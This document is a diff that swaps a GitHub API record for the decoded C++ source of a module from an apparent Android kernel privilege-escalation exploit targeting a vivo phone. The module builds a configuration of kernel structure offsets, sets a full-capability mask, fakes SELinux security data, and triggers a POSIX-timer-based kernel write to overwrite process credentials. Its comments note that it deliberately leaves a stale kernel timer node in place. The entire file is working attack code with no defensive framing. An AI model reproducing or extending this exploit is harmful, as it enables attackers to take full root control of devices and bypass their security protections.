@@ -1,1 +1,178 @@
-{"name":"posix_timer_route.cpp","path":"src/core/route/posix_timer_route.cpp","sha":"13e39f99a22164c086d05f8dd47897e52f5587c7","size":7903,"url":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/route/posix_timer_route.cpp?ref=vivo-iQOO12-I2220","html_url":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/route/posix_timer_route.cpp","git_url":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/13e39f99a22164c086d05f8dd47897e52f5587c7","download_url":"https://raw.githubusercontent.com/berkedel/ghostlock-app/vivo-iQOO12-I2220/src/core/route/posix_timer_route.cpp","type":"file","content":"I2luY2x1ZGUgInJvdXRlL3Bvc2l4X3RpbWVyX3JvdXRlLmgiCgojaW5jbHVk\nZSAia2VybmVsL3RhcmdldC5oIgoKI2lmIGRlZmluZWQoX19BTkRST0lEX18p\nCiNpbmNsdWRlICJzZXNzaW9uL2V4cGxvaXRfc2Vzc2lvbi5ocHAiCgojaW5j\nbHVkZSA8dW5pc3RkLmg+CiNlbmRpZgoKI2luY2x1ZGUgPGNzdGRpbnQ+Cgpu\nYW1lc3BhY2UgbHNwcml2aWxlZ2U6OnJvdXRlIHsKICAgIG5hbWVzcGFjZSB7\nCiAgICAgICAgY29uc3RleHByIHVpbnQ2NF90IGtQb3NpeFRpbWVyRnVsbENh\ncCA9IDB4MWZmZmZmZmZmZmZVTEw7CgogICAgICAgIHVpbnQ2NF90IGltYWdl\nX2FkZHJlc3ModWludDY0X3Qgb2Zmc2V0KSBub2V4Y2VwdCB7CiAgICAgICAg\nICAgIHJldHVybiBzdGF0aWNfY2FzdDx1aW50NjRfdD4oa2VybmVsOjpLSU1B\nR0VfVEVYVF9CQVNFKSArIG9mZnNldDsKICAgICAgICB9CiAgICB9IC8vIG5h\nbWVzcGFjZQoKICAgIGJvb2wgcG9zaXhfdGltZXJfZ2VvbWV0cnlfdmFsaWQo\nY29uc3QgcHJvZmlsZTo6VGFyZ2V0UHJvZmlsZSAmcHJvZmlsZSkgbm9leGNl\ncHQgewogICAgICAgIGNvbnN0IHByb2ZpbGU6Omtlcm5lbF9vZmZzZXRzICp2\nYWx1ZXMgPSBwcm9maWxlLnZhbHVlcygpOwogICAgICAgIGlmICghdmFsdWVz\nKSByZXR1cm4gZmFsc2U7CiAgICAgICAgY29uc3QgcHJvZmlsZTo6Um91dGVH\nZW9tZXRyeSAmZ2VvbWV0cnkgPSB2YWx1ZXMtPmdlb21ldHJ5OwogICAgICAg\nIHJldHVybiBnZW9tZXRyeS5wdGltZXJfY3JlYXRlX2xvdy5oYXNfdmFsdWUo\nKSAmJgogICAgICAgICAgICAgICBnZW9tZXRyeS5wdGltZXJfdGltZXJfc2l0\nZV9vZmZzZXQuaGFzX3ZhbHVlKCkgJiYKICAgICAgICAgICAgICAgZ2VvbWV0\ncnkucHRpbWVyX2FsbG9jX3NpemUuaGFzX3ZhbHVlKCkgJiYKICAgICAgICAg\nICAgICAgZ2VvbWV0cnkucHRpbWVyX2NyZWRfcmVxX3NpemUuaGFzX3ZhbHVl\nKCkgJiYKICAgICAgICAgICAgICAgZ2VvbWV0cnkucHRpbWVyX2NyZWRfYWxs\nb2Nfc2l6ZS5oYXNfdmFsdWUoKSAmJgogICAgICAgICAgICAgICBnZW9tZXRy\neS5wdGltZXJfdGFza19hbGxvY19zaXplLmhhc192YWx1ZSgpICYmCiAgICAg\nICAgICAgICAgIGdlb21ldHJ5LnB0aW1lcl9jb3B5X3Byb2Nlc3NfbG93Lmhh\nc192YWx1ZSgpICYmCiAgICAgICAgICAgICAgIGdlb21ldHJ5LnB0aW1lcl9w\nYW5pY19vbl93YXJuLmhhc192YWx1ZSgpICYmCiAgICAgICAgICAgICAgIGdl\nb21ldHJ5LnB0aW1lcl9yb290X3VzZXIuaGFzX3ZhbHVlKCkgJiYKICAgICAg\nICAgICAgICAgZ2VvbWV0cnkucHRpbWVyX2luaXRfdXNlcl9ucy5oYXNfdmFs\ndWUoKSAmJgogICAgICAgICAgICAgICBnZW9tZXRyeS5wdGltZXJfaW5pdF91\nY291bnRzLmhhc192YWx1ZSgpICYmCiAgICAgICAgICAgICAgIGdlb21ldHJ5\nLnB0aW1lcl9pbml0X2dyb3Vwcy5oYXNfdmFsdWUoKSAmJgogICAgICAgICAg\nICAgICBnZW9tZXRyeS5wdGltZXJfY3JlZF91aWRfb2ZmLmhhc192YWx1ZSgp\nICYmCiAgICAgICAgICAgICAgIGdlb21ldHJ5LnB0aW1lcl9jcmVkX2NhcHNf\nb2ZmLmhhc192YWx1ZSgpICYmCiAgICAgICAgICAgICAgIGdlb21ldHJ5LnB0\naW1lcl9jcmVkX3NlY3VyaXR5X29mZi5oYXNfdmFsdWUoKSAmJgogICAgICAg\nICAgICAgICBnZW9tZXRyeS5wdGltZXJfY3JlZF91c2VyX29mZi5oYXNfdmFs\ndWUoKSAmJgogICAgICAgICAgICAgICBnZW9tZXRyeS5wdGltZXJfY3JlZF91\nc2VyX25zX29mZi5oYXNfdmFsdWUoKSAmJgogICAgICAgICAgICAgICBnZW9t\nZXRyeS5wdGltZXJfY3JlZF91Y291bnRzX29mZi5oYXNfdmFsdWUoKSAmJgog\nICAgICAgICAgICAgICBnZW9tZXRyeS5wdGltZXJfY3JlZF9ncm91cHNfb2Zm\nLmhhc192YWx1ZSgpICYmCiAgICAgICAgICAgICAgIGdlb21ldHJ5LnB0aW1l\ncl9mYWtlX3RzZWNfb2ZmLmhhc192YWx1ZSgpICYmCiAgICAgICAgICAgICAg\nIGdlb21ldHJ5LnB0aW1lcl9zZWxpbnV4X2Jsb2Jfb2ZmLmhhc192YWx1ZSgp\nOwogICAgfQoKICAgIGJvb2wgcG9zaXhfdGltZXJfYnVpbGRfY29uZmlnKGNv\nbnN0IHByb2ZpbGU6OlRhcmdldFByb2ZpbGUgJnByb2ZpbGUsCiAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICBjb25zdCBtZW1vcnk6OlJlc29s\ndmVkQWRkcmVzc2VzICZhZGRyZXNzZXMsCiAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICBzdHJ1Y3QgcHRpbWVyX2NvbmZpZyAqY29uZmlnKSBu\nb2V4Y2VwdCB7CiAgICAgICAgaWYgKCFjb25maWcgfHwgIXBvc2l4X3RpbWVy\nX2dlb21ldHJ5X3ZhbGlkKHByb2ZpbGUpKSByZXR1cm4gZmFsc2U7CiAgICAg\nICAgY29uc3QgcHJvZmlsZTo6a2VybmVsX29mZnNldHMgKnZhbHVlcyA9IHBy\nb2ZpbGUudmFsdWVzKCk7CiAgICAgICAgY29uc3QgcHJvZmlsZTo6Um91dGVH\nZW9tZXRyeSAmZ2VvbWV0cnkgPSB2YWx1ZXMtPmdlb21ldHJ5OwogICAgICAg\nICh2b2lkKWFkZHJlc3NlczsKICAgICAgICBjb25zdCB1aW50NjRfdCB0aW1l\ncl9sb3cgPSBnZW9tZXRyeS5wdGltZXJfY3JlYXRlX2xvdy52YWx1ZV9vcigw\nKTsKICAgICAgICBjb25zdCB1aW50NjRfdCBzaXRlX29mZnNldCA9IGdlb21l\ndHJ5LnB0aW1lcl90aW1lcl9zaXRlX29mZnNldC52YWx1ZV9vcigwKTsKICAg\nICAgICBjb25zdCB1aW50MzJfdCB0aW1lcl9hbGxvYyA9IGdlb21ldHJ5LnB0\naW1lcl9hbGxvY19zaXplLnZhbHVlX29yKDApOwogICAgICAgIGNvbnN0IHVp\nbnQzMl90IGNyZWRfcmVxID0gZ2VvbWV0cnkucHRpbWVyX2NyZWRfcmVxX3Np\nemUudmFsdWVfb3IoMCk7CiAgICAgICAgY29uc3QgdWludDMyX3QgY3JlZF9h\nbGxvYyA9IGdlb21ldHJ5LnB0aW1lcl9jcmVkX2FsbG9jX3NpemUudmFsdWVf\nb3IoMCk7CiAgICAgICAgY29uc3QgdWludDMyX3QgdGFza19hbGxvYyA9IGdl\nb21ldHJ5LnB0aW1lcl90YXNrX2FsbG9jX3NpemUudmFsdWVfb3IoMCk7CiAg\nICAgICAgY29uc3QgdWludDY0X3QgY29weV9wcm9jZXNzID0gZ2VvbWV0cnku\ncHRpbWVyX2NvcHlfcHJvY2Vzc19sb3cudmFsdWVfb3IoMCk7CiAgICAgICAg\nY29uc3QgdWludDY0X3Qgcm9vdF91c2VyID0gZ2VvbWV0cnkucHRpbWVyX3Jv\nb3RfdXNlci52YWx1ZV9vcigwKTsKICAgICAgICBjb25zdCB1aW50NjRfdCBp\nbml0X3VzZXJfbnMgPSBnZW9tZXRyeS5wdGltZXJfaW5pdF91c2VyX25zLnZh\nbHVlX29yKDApOwogICAgICAgIGNvbnN0IHVpbnQ2NF90IGluaXRfdWNvdW50\ncyA9IGdlb21ldHJ5LnB0aW1lcl9pbml0X3Vjb3VudHMudmFsdWVfb3IoMCk7\nCiAgICAgICAgY29uc3QgdWludDY0X3QgaW5pdF9ncm91cHMgPSBnZW9tZXRy\neS5wdGltZXJfaW5pdF9ncm91cHMudmFsdWVfb3IoMCk7CiAgICAgICAgaWYg\nKCF0aW1lcl9sb3cgfHwgIXNpdGVfb2Zmc2V0IHx8ICF0aW1lcl9hbGxvYyB8\nfCAhY3JlZF9yZXEgfHwgIWNyZWRfYWxsb2MgfHwKICAgICAgICAgICAgIXRh\nc2tfYWxsb2MgfHwgIWNvcHlfcHJvY2VzcyB8fCAhcm9vdF91c2VyIHx8ICFp\nbml0X3VzZXJfbnMgfHwKICAgICAgICAgICAgIWluaXRfdWNvdW50cyB8fCAh\naW5pdF9ncm91cHMpIHsKICAgICAgICAgICAgcmV0dXJuIGZhbHNlOwogICAg\nICAgIH0KICAgICAgICBjb25maWctPnRpbWVyX3NpdGVfbG93MjEgPSB0aW1l\ncl9sb3c7CiAgICAgICAgY29uZmlnLT50aW1lcl9zaXRlX3N0YXRpYyA9IGlt\nYWdlX2FkZHJlc3Moc2l0ZV9vZmZzZXQpOwogICAgICAgIGNvbmZpZy0+dGlt\nZXJfYWxsb2Nfc2l6ZSA9IHRpbWVyX2FsbG9jOwogICAgICAgIGNvbmZpZy0+\nY3JlZF9yZXFfc2l6ZSA9IGNyZWRfcmVxOwogICAgICAgIGNvbmZpZy0+Y3Jl\nZF9hbGxvY19zaXplID0gY3JlZF9hbGxvYzsKICAgICAgICBjb25maWctPnRh\nc2tfYWxsb2Nfc2l6ZSA9IHRhc2tfYWxsb2M7CiAgICAgICAgY29uZmlnLT5j\nb3B5X3Byb2Nlc3NfbG93MjEgPSBjb3B5X3Byb2Nlc3M7CiAgICAgICAgY29u\nZmlnLT5pbWFnZV9iYXNlID0gc3RhdGljX2Nhc3Q8dWludDY0X3Q+KGtlcm5l\nbDo6S0lNQUdFX1RFWFRfQkFTRSk7CiAgICAgICAgY29uZmlnLT5yb290X3Vz\nZXJfb2ZmID0gcm9vdF91c2VyOwogICAgICAgIGNvbmZpZy0+aW5pdF91c2Vy\nX25zX29mZiA9IGluaXRfdXNlcl9uczsKICAgICAgICBjb25maWctPmluaXRf\ndWNvdW50c19vZmYgPSBpbml0X3Vjb3VudHM7CiAgICAgICAgY29uZmlnLT5p\nbml0X2dyb3Vwc19vZmYgPSBpbml0X2dyb3VwczsKICAgICAgICBjb25maWct\nPnNsaWRlID0gMDsKICAgICAgICBjb25maWctPmZ1bGxjYXAgPSBrUG9zaXhU\naW1lckZ1bGxDYXA7CiAgICAgICAgY29uZmlnLT5jcmVkX3VpZF9vZmYgPSBn\nZW9tZXRyeS5wdGltZXJfY3JlZF91aWRfb2ZmLnZhbHVlX29yKDApOwogICAg\nICAgIGNvbmZpZy0+Y3JlZF9jYXBzX29mZiA9IGdlb21ldHJ5LnB0aW1lcl9j\ncmVkX2NhcHNfb2ZmLnZhbHVlX29yKDApOwogICAgICAgIGNvbmZpZy0+Y3Jl\nZF9zZWN1cml0eV9vZmYgPSBnZW9tZXRyeS5wdGltZXJfY3JlZF9zZWN1cml0\neV9vZmYudmFsdWVfb3IoMCk7CiAgICAgICAgY29uZmlnLT5jcmVkX3VzZXJf\nb2ZmID0gZ2VvbWV0cnkucHRpbWVyX2NyZWRfdXNlcl9vZmYudmFsdWVfb3Io\nMCk7CiAgICAgICAgY29uZmlnLT5jcmVkX3VzZXJfbnNfb2ZmID0gZ2VvbWV0\ncnkucHRpbWVyX2NyZWRfdXNlcl9uc19vZmYudmFsdWVfb3IoMCk7CiAgICAg\nICAgY29uZmlnLT5jcmVkX3Vjb3VudHNfb2ZmID0gZ2VvbWV0cnkucHRpbWVy\nX2NyZWRfdWNvdW50c19vZmYudmFsdWVfb3IoMCk7CiAgICAgICAgY29uZmln\nLT5jcmVkX2dyb3Vwc19vZmYgPSBnZW9tZXRyeS5wdGltZXJfY3JlZF9ncm91\ncHNfb2ZmLnZhbHVlX29yKDApOwogICAgICAgIGNvbmZpZy0+ZmFrZV90c2Vj\nX29mZiA9IGdlb21ldHJ5LnB0aW1lcl9mYWtlX3RzZWNfb2ZmLnZhbHVlX29y\nKDApOwogICAgICAgIGNvbmZpZy0+c2VsaW51eF9ibG9iX29mZiA9IGdlb21l\ndHJ5LnB0aW1lcl9zZWxpbnV4X2Jsb2Jfb2ZmLnZhbHVlX29yKDApOwogICAg\nICAgIC8qIEFic2VudCA9IG5vIHZyLmtvIGRlLXRhZyBzdGFnZTsgMCBpcyBu\nZXZlciBhIHZhbGlkIGZ1bmNzIG9mZnNldC4gKi8KICAgICAgICBjb25maWct\nPnN5c19leGl0X3RwX2Z1bmNzX29mZiA9CiAgICAgICAgICAgICAgICBnZW9t\nZXRyeS5wdGltZXJfc3lzX2V4aXRfdHBfZnVuY3Nfb2ZmLnZhbHVlX29yKDAp\nOwogICAgICAgIC8qIFRoZSBjb3JlIHBpbnMgaXRzIHRyaWdnZXIgdGhyZWFk\ncyB0byBDUFUgMiBhbmQgcmVhZHMgdGhhdCBDUFUncwogICAgICAgICAqIHJh\ndyB0cmFjZSBidWZmZXI7IHRoZSBjb25maWcgbXVzdCBuYW1lIHRoZSBzYW1l\nIENQVS4gKi8KICAgICAgICBjb25maWctPmNwdSA9IDI7CiAgICAgICAgcmV0\ndXJuIHRydWU7CiAgICB9CgojaWYgZGVmaW5lZChfX0FORFJPSURfXykKICAg\nIG5hbWVzcGFjZSB7CiAgICAgICAgdm9pZCBmaWxsX3J1bnRpbWVfc3ltYm9s\ncyhjb25zdCBwcm9maWxlOjpUYXJnZXRQcm9maWxlICZwcm9maWxlLAogICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgc3RydWN0IHB0aW1lcl9j\nb25maWcgKmNvbmZpZykgbm9leGNlcHQgewogICAgICAgICAgICAodm9pZClw\ncm9maWxlOwogICAgICAgICAgICBjb25maWctPnNsaWRlID0gcHRpbWVyX3Ns\naWRlKCk7CiAgICAgICAgfQogICAgfSAvLyBuYW1lc3BhY2UKI2VuZGlmCgog\nICAgaW50MzJfdCBQb3NpeFRpbWVyUm91dGU6OnByZXBhcmUoKSBub2V4Y2Vw\ndCB7CiNpZiBkZWZpbmVkKF9fQU5EUk9JRF9fKQogICAgICAgIGlmICghcmVx\ndWVzdF8pIHsKICAgICAgICAgICAgc3RhdHVzID0gey5jb2RlID0gUk9VVEVf\nVU5TVVBQT1JURUR9OwogICAgICAgICAgICByZXR1cm4gLTE7CiAgICAgICAg\nfQogICAgICAgIGlmICghcHRpbWVyX3JlYWR5KCkpIHsKICAgICAgICAgICAg\nc3RhdHVzID0gey5jb2RlID0gUk9VVEVfRElSVFlfRkFJTFVSRX07CiAgICAg\nICAgICAgIHJldHVybiAtMTsKICAgICAgICB9CiAgICAgICAgcmV0dXJuIDA7\nCiNlbHNlCiAgICAgICAgc3RhdHVzID0gey5jb2RlID0gUk9VVEVfVU5TVVBQ\nT1JURUR9OwogICAgICAgIHJldHVybiAtMTsKI2VuZGlmCiAgICB9CgogICAg\nUm91dGVTdGF0dXMgUG9zaXhUaW1lclJvdXRlOjpleGVjdXRlKCkgewojaWYg\nZGVmaW5lZChfX0FORFJPSURfXykKICAgICAgICBpZiAoIXJlcXVlc3RfKSB7\nCiAgICAgICAgICAgIHN0YXR1cyA9IHsuY29kZSA9IFJPVVRFX1VOU1VQUE9S\nVEVEfTsKICAgICAgICAgICAgcmV0dXJuIHN0YXR1czsKICAgICAgICB9CiAg\nICAgICAgaW50MzJfdCBmYWtlID0gMDsKICAgICAgICBpZiAocmVxdWVzdF8t\nPm1vZGUgPT0gbWVtb3J5OjpXcml0ZU1vZGU6OkNyZWRlbnRpYWwpIHsKICAg\nICAgICAgICAgZmFrZSA9IDE7CiAgICAgICAgfSBlbHNlIGlmIChyZXF1ZXN0\nXy0+bW9kZSAhPSBtZW1vcnk6OldyaXRlTW9kZTo6WmVybykgewogICAgICAg\nICAgICBzdGF0dXMgPSB7LmNvZGUgPSBST1VURV9VTlNVUFBPUlRFRCwgLnN0\nZXAgPSAxfTsKICAgICAgICAgICAgcmV0dXJuIHN0YXR1czsKICAgICAgICB9\nCiAgICAgICAgc3RydWN0IHB0aW1lcl9jb25maWcgY29uZmlne307CiAgICAg\nICAgaWYgKCFwb3NpeF90aW1lcl9idWlsZF9jb25maWcoc2Vzc2lvbjo6Z19l\neHBsb2l0X3Nlc3Npb24ucHJvZmlsZSwKICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICBzZXNzaW9uOjpnX2V4cGxvaXRfc2Vzc2lvbi5h\nZGRyZXNzZXMsICZjb25maWcpKSB7CiAgICAgICAgICAgIHN0YXR1cyA9IHsu\nY29kZSA9IFJPVVRFX0RJUlRZX0ZBSUxVUkUsIC5zdGVwID0gMn07CiAgICAg\nICAgICAgIHJldHVybiBzdGF0dXM7CiAgICAgICAgfQogICAgICAgIGZpbGxf\ncnVudGltZV9zeW1ib2xzKHNlc3Npb246OmdfZXhwbG9pdF9zZXNzaW9uLnBy\nb2ZpbGUsICZjb25maWcpOwogICAgICAgIGlmIChwdGltZXJfd3JpdGUoJmNv\nbmZpZywgc3RhdGljX2Nhc3Q8dWludDY0X3Q+KHJlcXVlc3RfLT50YXJnZXQp\nLCBmYWtlKSA9PSAwKSB7CiAgICAgICAgICAgIC8qIFRoZSBzdGFsZSB0aW1l\ncnF1ZXVlIG5vZGUgY2Fubm90IGJlIGRpc2FybWVkOiB1c2Vyc3BhY2UgaXMK\nICAgICAgICAgICAgICogY29uc2lzdGVudCwgdGhlIGtlcm5lbCBzaWRlIGlz\nIGRlbGliZXJhdGVseSBub3QgcmVjbGFpbWVkLiAqLwogICAgICAgICAgICBz\ndGF0dXMgPSB7LmNvZGUgPSBST1VURV9PSywgLnVzZXJzcGFjZV9jbGVhbiA9\nIDEsIC5rZXJuZWxfZGlzYXJtZWQgPSAwfTsKICAgICAgICB9IGVsc2Ugewog\nICAgICAgICAgICBzdGF0dXMgPSB7LmNvZGUgPSBST1VURV9ESVJUWV9GQUlM\nVVJFLCAudXNlcnNwYWNlX2NsZWFuID0gMSwKICAgICAgICAgICAgICAgICAg\nICAgIC5rZXJuZWxfZGlzYXJtZWQgPSAwfTsKICAgICAgICB9CiAgICAgICAg\ncmV0dXJuIHN0YXR1czsKI2Vsc2UKICAgICAgICBzdGF0dXMgPSB7LmNvZGUg\nPSBST1VURV9VTlNVUFBPUlRFRH07CiAgICAgICAgcmV0dXJuIHN0YXR1czsK\nI2VuZGlmCiAgICB9CgogICAgdm9pZCBQb3NpeFRpbWVyUm91dGU6OmRpc2Fy\nbSgpIG5vZXhjZXB0IHsKICAgICAgICAvKiBEZWxpYmVyYXRlbHkgZW1wdHk6\nIHJlYXBpbmcgdGhlIHN0YWxlIG5vZGUgY2FuIHBhbmljIHRoZSBrZXJuZWwu\nICovCiAgICB9CgogICAgdm9pZCBQb3NpeFRpbWVyUm91dGU6OmRlc3Ryb3ko\nKSBub2V4Y2VwdCB7CiAgICAgICAgLyogVGhlIGNvcmUga2VlcHMgaXRzIG93\nbmVkIHBhZ2VzL3NvY2tldHMgdW50aWwgcHJvY2VzcyBleGl0LiAqLwogICAg\nfQoKICAgIFJvdXRlU3RhdHVzIGRvX3Bvc2l4X3RpbWVyX3dyaXRlX3JvdXRl\nKGNvbnN0IG1lbW9yeTo6V3JpdGVSZXF1ZXN0ICpyZXF1ZXN0KSB7CiAgICAg\nICAgUG9zaXhUaW1lclJvdXRlIHJvdXRlKHJlcXVlc3QpOwogICAgICAgIHJl\ndHVybiBydW5fcm91dGVfbGlmZWN5Y2xlKHJvdXRlKTsKICAgIH0KfSAvLyBu\nYW1lc3BhY2UgbHNwcml2aWxlZ2U6OnJvdXRlCg==\n","encoding":"base64","_links":{"self":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/route/posix_timer_route.cpp?ref=vivo-iQOO12-I2220","git":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/13e39f99a22164c086d05f8dd47897e52f5587c7","html":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/route/posix_timer_route.cpp"}}
+#include "route/posix_timer_route.h"
+
+#include "kernel/target.h"
+
+#if defined(__ANDROID__)
+#include "session/exploit_session.hpp"
+
+#include <unistd.h>
+#endif
+
+#include <cstdint>
+
+namespace lsprivilege::route {
+    namespace {
+        constexpr uint64_t kPosixTimerFullCap = 0x1ffffffffffULL;
+
+        uint64_t image_address(uint64_t offset) noexcept {
+            return static_cast<uint64_t>(kernel::KIMAGE_TEXT_BASE) + offset;
+        }
+    } // namespace
+
+    bool posix_timer_geometry_valid(const profile::TargetProfile &profile) noexcept {
+        const profile::kernel_offsets *values = profile.values();
+        if (!values) return false;
+        const profile::RouteGeometry &geometry = values->geometry;
+        return geometry.ptimer_create_low.has_value() &&
+               geometry.ptimer_timer_site_offset.has_value() &&
+               geometry.ptimer_alloc_size.has_value() &&
+               geometry.ptimer_cred_req_size.has_value() &&
+               geometry.ptimer_cred_alloc_size.has_value() &&
+               geometry.ptimer_task_alloc_size.has_value() &&
+               geometry.ptimer_copy_process_low.has_value() &&
+               geometry.ptimer_panic_on_warn.has_value() &&
+               geometry.ptimer_root_user.has_value() &&
+               geometry.ptimer_init_user_ns.has_value() &&
+               geometry.ptimer_init_ucounts.has_value() &&
+               geometry.ptimer_init_groups.has_value() &&
+               geometry.ptimer_cred_uid_off.has_value() &&
+               geometry.ptimer_cred_caps_off.has_value() &&
+               geometry.ptimer_cred_security_off.has_value() &&
+               geometry.ptimer_cred_user_off.has_value() &&
+               geometry.ptimer_cred_user_ns_off.has_value() &&
+               geometry.ptimer_cred_ucounts_off.has_value() &&
+               geometry.ptimer_cred_groups_off.has_value() &&
+               geometry.ptimer_fake_tsec_off.has_value() &&
+               geometry.ptimer_selinux_blob_off.has_value();
+    }
+
+    bool posix_timer_build_config(const profile::TargetProfile &profile,
+                                  const memory::ResolvedAddresses &addresses,
+                                  struct ptimer_config *config) noexcept {
+        if (!config || !posix_timer_geometry_valid(profile)) return false;
+        const profile::kernel_offsets *values = profile.values();
+        const profile::RouteGeometry &geometry = values->geometry;
+        (void)addresses;
+        const uint64_t timer_low = geometry.ptimer_create_low.value_or(0);
+        const uint64_t site_offset = geometry.ptimer_timer_site_offset.value_or(0);
+        const uint32_t timer_alloc = geometry.ptimer_alloc_size.value_or(0);
+        const uint32_t cred_req = geometry.ptimer_cred_req_size.value_or(0);
+        const uint32_t cred_alloc = geometry.ptimer_cred_alloc_size.value_or(0);
+        const uint32_t task_alloc = geometry.ptimer_task_alloc_size.value_or(0);
+        const uint64_t copy_process = geometry.ptimer_copy_process_low.value_or(0);
+        const uint64_t root_user = geometry.ptimer_root_user.value_or(0);
+        const uint64_t init_user_ns = geometry.ptimer_init_user_ns.value_or(0);
+        const uint64_t init_ucounts = geometry.ptimer_init_ucounts.value_or(0);
+        const uint64_t init_groups = geometry.ptimer_init_groups.value_or(0);
+        if (!timer_low || !site_offset || !timer_alloc || !cred_req || !cred_alloc ||
+            !task_alloc || !copy_process || !root_user || !init_user_ns ||
+            !init_ucounts || !init_groups) {
+            return false;
+        }
+        config->timer_site_low21 = timer_low;
+        config->timer_site_static = image_address(site_offset);
+        config->timer_alloc_size = timer_alloc;
+        config->cred_req_size = cred_req;
+        config->cred_alloc_size = cred_alloc;
+        config->task_alloc_size = task_alloc;
+        config->copy_process_low21 = copy_process;
+        config->image_base = static_cast<uint64_t>(kernel::KIMAGE_TEXT_BASE);
+        config->root_user_off = root_user;
+        config->init_user_ns_off = init_user_ns;
+        config->init_ucounts_off = init_ucounts;
+        config->init_groups_off = init_groups;
+        config->slide = 0;
+        config->fullcap = kPosixTimerFullCap;
+        config->cred_uid_off = geometry.ptimer_cred_uid_off.value_or(0);
+        config->cred_caps_off = geometry.ptimer_cred_caps_off.value_or(0);
+        config->cred_security_off = geometry.ptimer_cred_security_off.value_or(0);
+        config->cred_user_off = geometry.ptimer_cred_user_off.value_or(0);
+        config->cred_user_ns_off = geometry.ptimer_cred_user_ns_off.value_or(0);
+        config->cred_ucounts_off = geometry.ptimer_cred_ucounts_off.value_or(0);
+        config->cred_groups_off = geometry.ptimer_cred_groups_off.value_or(0);
+        config->fake_tsec_off = geometry.ptimer_fake_tsec_off.value_or(0);
+        config->selinux_blob_off = geometry.ptimer_selinux_blob_off.value_or(0);
+        /* Absent = no vr.ko de-tag stage; 0 is never a valid funcs offset. */
+        config->sys_exit_tp_funcs_off =
+                geometry.ptimer_sys_exit_tp_funcs_off.value_or(0);
+        /* The core pins its trigger threads to CPU 2 and reads that CPU's
+         * raw trace buffer; the config must name the same CPU. */
+        config->cpu = 2;
+        return true;
+    }
+
+#if defined(__ANDROID__)
+    namespace {
+        void fill_runtime_symbols(const profile::TargetProfile &profile,
+                                  struct ptimer_config *config) noexcept {
+            (void)profile;
+            config->slide = ptimer_slide();
+        }
+    } // namespace
+#endif
+
+    int32_t PosixTimerRoute::prepare() noexcept {
+#if defined(__ANDROID__)
+        if (!request_) {
+            status = {.code = ROUTE_UNSUPPORTED};
+            return -1;
+        }
+        if (!ptimer_ready()) {
+            status = {.code = ROUTE_DIRTY_FAILURE};
+            return -1;
+        }
+        return 0;
+#else
+        status = {.code = ROUTE_UNSUPPORTED};
+        return -1;
+#endif
+    }
+
+    RouteStatus PosixTimerRoute::execute() {
+#if defined(__ANDROID__)
+        if (!request_) {
+            status = {.code = ROUTE_UNSUPPORTED};
+            return status;
+        }
+        int32_t fake = 0;
+        if (request_->mode == memory::WriteMode::Credential) {
+            fake = 1;
+        } else if (request_->mode != memory::WriteMode::Zero) {
+            status = {.code = ROUTE_UNSUPPORTED, .step = 1};
+            return status;
+        }
+        struct ptimer_config config{};
+        if (!posix_timer_build_config(session::g_exploit_session.profile,
+                                      session::g_exploit_session.addresses, &config)) {
+            status = {.code = ROUTE_DIRTY_FAILURE, .step = 2};
+            return status;
+        }
+        fill_runtime_symbols(session::g_exploit_session.profile, &config);
+        if (ptimer_write(&config, static_cast<uint64_t>(request_->target), fake) == 0) {
+            /* The stale timerqueue node cannot be disarmed: userspace is
+             * consistent, the kernel side is deliberately not reclaimed. */
+            status = {.code = ROUTE_OK, .userspace_clean = 1, .kernel_disarmed = 0};
+        } else {
+            status = {.code = ROUTE_DIRTY_FAILURE, .userspace_clean = 1,
+                      .kernel_disarmed = 0};
+        }
+        return status;
+#else
+        status = {.code = ROUTE_UNSUPPORTED};
+        return status;
+#endif
+    }
+
+    void PosixTimerRoute::disarm() noexcept {
+        /* Deliberately empty: reaping the stale node can panic the kernel. */
+    }
+
+    void PosixTimerRoute::destroy() noexcept {
+        /* The core keeps its owned pages/sockets until process exit. */
+    }
+
+    RouteStatus do_posix_timer_write_route(const memory::WriteRequest *request) {
+        PosixTimerRoute route(request);
+        return run_route_lifecycle(route);
+    }
+} // namespace lsprivilege::route
